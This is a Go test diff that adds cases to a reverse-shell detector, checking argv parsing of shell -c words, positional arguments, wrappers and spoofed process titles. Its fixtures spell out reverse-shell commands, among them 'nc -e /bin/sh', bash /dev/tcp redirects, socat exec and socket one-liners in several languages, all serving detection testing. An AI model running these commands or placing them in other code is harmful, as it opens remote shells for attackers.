@@ -381,6 +381,45 @@ func TestDetectReverseShells(t *testing.T) {
 			},
 			wantCount: 1,
 		},
+
+		// A shell's argv read with its word boundaries: only the word after -c
+		// is code; the words after it are the payload's positional arguments
+		// ($0, $1, ...), text like any other program's arguments.
+		{name: "reverse-shell text in a shell's positional arg", processes: []Process{argvProcess("sh", "sh", "-c", "echo", "x; nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "interactive shell text in a positional arg", processes: []Process{argvProcess("bash", "bash", "-c", "echo", "bash -i")}, wantCount: 0},
+		{name: "socat text in a positional arg", processes: []Process{argvProcess("sh", "sh", "-c", "echo", "socat tcp:1.2.3.4:4444 exec:sh")}, wantCount: 0},
+		{name: "empty code word with a reverse shell in the next arg", processes: []Process{argvProcess("sh", "sh", "-c", "", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "busybox shell with reverse-shell text in a positional arg", processes: []Process{argvProcess("busybox", "busybox", "sh", "-c", "echo", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "nohup'd shell with reverse-shell text in a positional arg", processes: []Process{argvProcess("nohup", "nohup", "sh", "-c", "echo", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		{name: "reverse-shell text quoted inside the code word", processes: []Process{argvProcess("sh", "sh", "-c", "echo 'nc -e /bin/sh h 4444'")}, wantCount: 0},
+		// `sh -c sh -c 'nc ...'` runs the command `sh` with $0=-c: the words
+		// after the code are not a nested shell's options.
+		{name: "positional args are not a nested shell's options", processes: []Process{argvProcess("sh", "sh", "-c", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 0},
+		// The same patterns stay detected when the code is in the -c word.
+		{name: "reverse shell in the -c word", processes: []Process{argvProcess("sh", "sh", "-c", "x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "reverse shell in a -lc word", processes: []Process{argvProcess("sh", "sh", "-lc", "x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "reverse shell after -o with a value", processes: []Process{argvProcess("bash", "bash", "-o", "pipefail", "-c", "nc -e /bin/sh evilhost 4444")}, wantCount: 1},
+		{name: "reverse shell after an echo in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "echo 'hi'; nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "bash tcp redirect in the code word", processes: []Process{argvProcess("bash", "bash", "-c", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")}, wantCount: 1},
+		{name: "socat in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "socat tcp:10.0.0.1:4444 exec:sh")}, wantCount: 1},
+		{name: "python one-liner in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "python3 -c 'import socket;s=socket.socket()'")}, wantCount: 1},
+		{name: "perl -MIO in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "perl -MIO::Socket -e 1")}, wantCount: 1},
+		{name: "php -r in the code word", processes: []Process{argvProcess("sh", "sh", "-c", `php -r '$s=fsockopen("10.0.0.1",4444);'`)}, wantCount: 1},
+		{name: "ruby -rsocket in the code word", processes: []Process{argvProcess("sh", "sh", "-c", "ruby -rsocket -e 1")}, wantCount: 1},
+		{name: "pwsh -c with a TCP client", processes: []Process{argvProcess("pwsh", "pwsh", "-c", "$c=New-Object System.Net.Sockets.TCPClient('10.0.0.1',4444)")}, wantCount: 1},
+		{name: "busybox shell with a reverse shell in the -c word", processes: []Process{argvProcess("busybox", "busybox", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "env-wrapped shell with a reverse shell in the -c word", processes: []Process{argvProcess("env", "env", "A=1", "sh", "-c", "nc -e /bin/sh h 4444")}, wantCount: 1},
+		{name: "nested shell -c word", processes: []Process{argvProcess("sh", "sh", "-c", "sh -c 'nc -e /bin/sh h 4444'")}, wantCount: 1},
+		{name: "nc -e as argv", processes: []Process{argvProcess("nc", "nc", "-e", "/bin/sh", "h", "4444")}, wantCount: 1},
+		{name: "python -c as argv", processes: []Process{argvProcess("python3", "python3", "-c", "import socket;s=socket.socket()")}, wantCount: 1},
+		{name: "one-word argv keeps the space-split reading", processes: []Process{argvProcess("sh", "sh -c x; nc -e /bin/sh h 4444")}, wantCount: 1},
+		// A spoofed process title (exec -a 'nc -e ...' sleep 30) is matched on
+		// purpose: argv[0] is read as words split by spaces.
+		{name: "spoofed title reading as nc -e", processes: []Process{argvProcess("sleep", "nc -e /bin/bash 192.168.1.1 4444", "30")}, wantCount: 1},
+		{name: "spoofed title reading as a bash redirect", processes: []Process{argvProcess("sleep", "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "30")}, wantCount: 1},
+		// /dev/tcp is a shell builtin: a redirect anywhere on the command line
+		// counts, also in a positional argument (see reverseShellAnywhere).
+		{name: "/dev/tcp in a positional arg stays flagged", processes: []Process{argvProcess("bash", "bash", "-c", `eval "$1"`, "_", "exec 3<>/dev/tcp/10.0.0.1/4444")}, wantCount: 1},
 	}
 
 	for _, tt := range tests {
@@ -391,6 +430,12 @@ func TestDetectReverseShells(t *testing.T) {
 			}
 		})
 	}
+}
+
+// argvProcess builds a process the way the collector records one: Argv with
+// its word boundaries and Command as the space-joined form.
+func argvProcess(name string, argv ...string) Process {
+	return Process{PID: 1, User: "1000", Name: name, Argv: argv, Command: strings.Join(argv, " ")}
 }
 
 // snapshotWith builds a minimal MonitorSnapshot carrying a single process with
